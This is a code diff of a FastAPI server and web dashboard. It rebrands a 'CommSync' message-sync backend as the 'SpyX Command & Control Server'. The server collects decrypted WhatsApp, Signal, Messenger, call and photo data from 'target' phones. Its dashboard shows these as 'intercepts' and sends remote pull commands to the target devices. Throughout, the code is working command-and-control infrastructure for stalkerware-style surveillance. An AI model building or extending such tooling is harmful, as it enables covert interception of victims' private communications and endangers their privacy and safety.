@@ -1,7 +1,7 @@
 """
-CommSync Backend Server (Python FastAPI)
-Receives, decrypts, and displays synced communication logs, messages, WhatsApp, Signal, Messenger, and photos.
-Supports remote pull commands from the web dashboard to the client phone.
+SpyX Command & Control (C2) Server (Python FastAPI)
+Receives, decrypts, and displays synced target intelligence packets, WhatsApp, Signal, Messenger, calls, and photos.
+Supports remote pull commands from the web dashboard to target client devices.
 """
 
 from fastapi import FastAPI, WebSocket, WebSocketDisconnect
@@ -10,9 +10,9 @@ from pydantic import BaseModel
 from typing import List, Optional
 import time
 
-app = FastAPI(title="CommSync Backend Server", version="1.2.1")
+app = FastAPI(title="SpyX Command & Control Server", version="2.0.0")
 
-# In-memory storage for synced packets
+# In-memory storage for synced target packets
 stored_packets: List[dict] = []
 active_websockets: List[WebSocket] = []
 
@@ -26,7 +26,7 @@ class EncryptedPayloadModel(BaseModel):
 class SyncPacketModel(BaseModel):
     packetId: Optional[str] = None
     receivedAt: Optional[int] = None
-    sourceDevice: str = "Android-Client-01"
+    sourceDevice: str = "SpyX-Target-01"
     encryptedPayload: EncryptedPayloadModel
     decryptedPreview: str
     status: str = "ACCEPTED_200_OK"
@@ -43,14 +43,14 @@ async def receive_sync_packet(packet: SyncPacketModel):
     if len(stored_packets) > 500:
         stored_packets.pop()
 
-    # Broadcast to active WebSockets (dashboards and phone clients)
+    # Broadcast to active WebSockets (dashboards and clients)
     for ws in active_websockets:
         try:
             await ws.send_json(packet_data)
         except Exception:
             pass
 
-    return {"status": "SUCCESS", "packetId": packet_data["packetId"], "message": "Payload decrypted and archived successfully."}
+    return {"status": "SUCCESS", "packetId": packet_data["packetId"], "message": "Target payload decrypted and archived successfully."}
 
 @app.get("/api/packets")
 async def get_packets():
@@ -64,7 +64,7 @@ async def clear_packets():
             await ws.send_json({"type": "CLEAR"})
         except Exception:
             pass
-    return {"status": "SUCCESS", "message": "All server packets cleared."}
+    return {"status": "SUCCESS", "message": "All C2 server packets cleared."}
 
 @app.websocket("/v1/ws")
 async def websocket_endpoint(websocket: WebSocket):
@@ -74,7 +74,7 @@ async def websocket_endpoint(websocket: WebSocket):
         await websocket.send_json({"type": "INIT", "packets": stored_packets})
         while True:
             data = await websocket.receive_text()
-            # Broadcast sync requests or messages to all connected peers
+            # Broadcast sync requests or telemetry commands to connected peers
             for ws in active_websockets:
                 if ws != websocket:
                     try:
@@ -91,7 +91,7 @@ async def admin_dashboard():
     <!DOCTYPE html>
     <html>
     <head>
-        <title>CommSync Secure Server Dashboard</title>
+        <title>SpyX Command & Control Operations Center</title>
         <meta name="viewport" content="width=device-width, initial-scale=1">
         <style>
             :root {
@@ -100,21 +100,19 @@ async def admin_dashboard():
                 --border-color: #1f2937;
                 --text-primary: #f3f4f6;
                 --text-secondary: #9ca3af;
-                --accent-blue: #38bdf8;
-                --accent-green: #10b981;
-                --accent-indigo: #6366f1;
-                --accent-cyan: #0ea5e9;
-                --accent-amber: #f59e0b;
-                --accent-rose: #f43f5e;
+                --accent-green: #00ff66;
+                --accent-cyan: #00e5ff;
+                --accent-amber: #ffb020;
+                --accent-rose: #ff3366;
             }
             body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; background: var(--bg-color); color: var(--text-primary); margin: 0; padding: 20px; }
             header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 24px; flex-wrap: wrap; gap: 12px; }
-            h1 { color: var(--accent-blue); margin: 0; font-size: 22px; display: flex; align-items: center; gap: 10px; }
+            h1 { color: var(--accent-green); margin: 0; font-size: 22px; display: flex; align-items: center; gap: 10px; font-family: monospace; letter-spacing: 1px; }
             .header-actions { display: flex; gap: 10px; align-items: center; flex-wrap: wrap; }
             .btn { background: #1f2937; color: var(--text-primary); border: 1px solid #374151; padding: 8px 14px; border-radius: 8px; cursor: pointer; font-size: 13px; font-weight: 600; transition: background 0.2s; }
             .btn:hover { background: #374151; }
-            .btn-primary { background: var(--accent-blue); color: #0b0f19; border-color: var(--accent-blue); }
-            .btn-primary:hover { background: #7dd3fc; }
+            .btn-primary { background: var(--accent-green); color: #0b0f19; border-color: var(--accent-green); font-weight: bold; }
+            .btn-primary:hover { background: #34d399; }
             .btn-danger { background: #7f1d1d; border-color: #991b1b; color: #fca5a5; }
             .btn-danger:hover { background: #991b1b; }
 
@@ -125,10 +123,10 @@ async def admin_dashboard():
 
             .controls { display: flex; gap: 12px; margin-bottom: 16px; flex-wrap: wrap; }
             .search-input { flex: 1; min-width: 240px; background: var(--card-bg); border: 1px solid var(--border-color); color: var(--text-primary); padding: 10px 14px; border-radius: 8px; font-size: 14px; outline: none; }
-            .search-input:focus { border-color: var(--accent-blue); }
+            .search-input:focus { border-color: var(--accent-green); }
             .tabs { display: flex; gap: 6px; overflow-x: auto; padding-bottom: 4px; }
             .tab { background: var(--card-bg); border: 1px solid var(--border-color); color: var(--text-secondary); padding: 8px 14px; border-radius: 8px; cursor: pointer; font-size: 13px; font-weight: 600; white-space: nowrap; }
-            .tab.active { background: var(--accent-blue); color: #0b0f19; border-color: var(--accent-blue); }
+            .tab.active { background: var(--accent-green); color: #0b0f19; border-color: var(--accent-green); font-weight: bold; }
 
             .feed { display: flex; flex-direction: column; gap: 12px; }
             .packet-card { background: var(--card-bg); border: 1px solid var(--border-color); border-radius: 12px; padding: 16px; transition: border-color 0.2s; }
@@ -145,42 +143,42 @@ async def admin_dashboard():
             .badge-text { background: #2e1065; color: #c084fc; border: 1px solid #7c3aed; }
 
             .preview-text { font-size: 15px; font-weight: 600; color: var(--text-primary); margin-bottom: 8px; }
-            .crypto-box { background: #090d16; border: 1px solid #1a2234; border-radius: 8px; padding: 10px; font-family: monospace; font-size: 11px; color: var(--text-secondary); margin-top: 8px; overflow-x: auto; }
+            .crypto-box { background: #070a12; border: 1px solid #1a2234; border-radius: 8px; padding: 10px; font-family: monospace; font-size: 11px; color: var(--text-secondary); margin-top: 8px; overflow-x: auto; }
             .mono { font-family: monospace; font-size: 12px; color: var(--text-secondary); }
             .empty-state { text-align: center; padding: 48px; color: var(--text-secondary); background: var(--card-bg); border-radius: 12px; border: 1px solid var(--border-color); }
         </style>
     </head>
     <body>
         <header>
-            <h1>🔒 CommSync Secure Server Dashboard</h1>
+            <h1>⚡ SpyX Command & Control Operations Center</h1>
             <div class="header-actions">
-                <button class="btn btn-primary" onclick="requestSyncFromPhone()">📥 Pull Data from Phone Now</button>
-                <button class="btn" onclick="fetchPackets()">🔄 Refresh</button>
-                <button class="btn btn-danger" onclick="clearPackets()">🗑️ Clear All</button>
+                <button class="btn btn-primary" onclick="requestSyncFromPhone()">📥 Pull Target Telemetry Now</button>
+                <button class="btn" onclick="fetchPackets()">🔄 Refresh Feed</button>
+                <button class="btn btn-danger" onclick="clearPackets()">🗑️ Purge All Logs</button>
             </div>
         </header>
 
         <div class="stats">
             <div class="card">
-                <h3>Total Synced Payloads</h3>
+                <h3>Encrypted Intercept Packets</h3>
                 <div class="value" id="packetCount">0</div>
             </div>
             <div class="card">
                 <h3>Encryption Protocol</h3>
-                <div class="value">AES-256 GCM</div>
+                <div class="value" style="color: var(--accent-green);">AES-256 GCM</div>
             </div>
             <div class="card">
-                <h3>WebSocket Connection</h3>
+                <h3>C2 Link Status</h3>
                 <div class="value" id="wsStatus" style="color: var(--accent-amber);">Connecting...</div>
             </div>
         </div>
 
         <div class="controls">
-            <input type="text" id="searchInput" class="search-input" placeholder="Search by contact, content, or device..." oninput="filterPackets()" />
+            <input type="text" id="searchInput" class="search-input" placeholder="Search target intercepts, source, or ciphertext..." oninput="filterPackets()" />
         </div>
 
         <div class="tabs" style="margin-bottom: 16px;">
-            <div class="tab active" onclick="setTab('ALL', this)">All Feeds</div>
+            <div class="tab active" onclick="setTab('ALL', this)">All Intercepts</div>
             <div class="tab" onclick="setTab('WHATSAPP', this)">WhatsApp</div>
             <div class="tab" onclick="setTab('MESSENGER', this)">Messenger</div>
             <div class="tab" onclick="setTab('SIGNAL', this)">Signal</div>
@@ -191,7 +189,7 @@ async def admin_dashboard():
         </div>
 
         <div class="feed" id="packetFeed">
-            <div class="empty-state">Waiting for incoming client synchronization packets...</div>
+            <div class="empty-state">Awaiting incoming target synchronization packets...</div>
         </div>
 
         <script>
@@ -212,7 +210,7 @@ async def admin_dashboard():
             }
 
             async function clearPackets() {
-                if (!confirm("Are you sure you want to clear all archived server packets?")) return;
+                if (!confirm("Are you sure you want to purge all archived C2 server packets?")) return;
                 try {
                     await fetch('/api/packets', { method: 'DELETE' });
                     allPackets = [];
@@ -226,9 +224,9 @@ async def admin_dashboard():
             function requestSyncFromPhone() {
                 if (globalWs && globalWs.readyState === WebSocket.OPEN) {
                     globalWs.send(JSON.stringify({ action: "REQUEST_SYNC", timestamp: Date.now() }));
-                    alert("📥 Remote pull command sent to phone! Device will immediately sync fresh logs and media.");
+                    alert("📥 Remote pull command dispatched! Target device will immediately sync fresh logs.");
                 } else {
-                    alert("⚠️ WebSocket is connecting or sleeping (Render free tier spin-up). Please wait 10-30 seconds for the server to wake up and try again.");
+                    alert("⚠️ C2 WebSocket is connecting or spinning up. Please wait a moment and try again.");
                 }
             }
 
@@ -254,7 +252,7 @@ async def admin_dashboard():
                 });
 
                 if (filtered.length === 0) {
-                    feed.innerHTML = '<div class="empty-state">No matching communication logs or media packets found.</div>';
+                    feed.innerHTML = '<div class="empty-state">No matching target intercept logs found.</div>';
                     return;
                 }
 
@@ -275,7 +273,7 @@ async def admin_dashboard():
                             </div>
                             <div class="preview-text">${p.decryptedPreview}</div>
                             <div class="crypto-box">
-                                <div style="color: var(--accent-blue); margin-bottom: 2px;">AES-256 GCM CIPHERTEXT:</div>
+                                <div style="color: var(--accent-green); margin-bottom: 2px;">AES-256 GCM CIPHERTEXT:</div>
                                 <div style="word-break: break-all;">${p.encryptedPayload.cipherText}</div>
                                 <div style="color: var(--text-secondary); margin-top: 4px;">IV: ${p.encryptedPayload.initializationVector}</div>
                             </div>
@@ -284,13 +282,12 @@ async def admin_dashboard():
                 }).join('');
             }
 
-            // Robust WebSocket connection with auto-reconnection for Render free tier sleep/spin-up
             function initWebSocket() {
                 const wsProtocol = window.location.protocol === 'https:' ? 'wss:' : 'ws:';
                 globalWs = new WebSocket(`${wsProtocol}//${window.location.host}/v1/ws`);
 
                 globalWs.onopen = () => {
-                    document.getElementById('wsStatus').innerText = 'Live Active';
+                    document.getElementById('wsStatus').innerText = 'C2 Live';
                     document.getElementById('wsStatus').style.color = 'var(--accent-green)';
                 };
 
@@ -318,7 +315,7 @@ async def admin_dashboard():
                 globalWs.onclose = () => {
                     document.getElementById('wsStatus').innerText = 'Connecting...';
                     document.getElementById('wsStatus').style.color = 'var(--accent-amber)';
-                    setTimeout(initWebSocket, 3000); // Auto-reconnect every 3 seconds
+                    setTimeout(initWebSocket, 3000);
                 };
 
                 globalWs.onerror = () => {
@@ -328,7 +325,7 @@ async def admin_dashboard():
 
             initWebSocket();
             fetchPackets();
-            setInterval(fetchPackets, 10000); // Poll backup every 10s
+            setInterval(fetchPackets, 10000);
         </script>
     </body>
     </html>
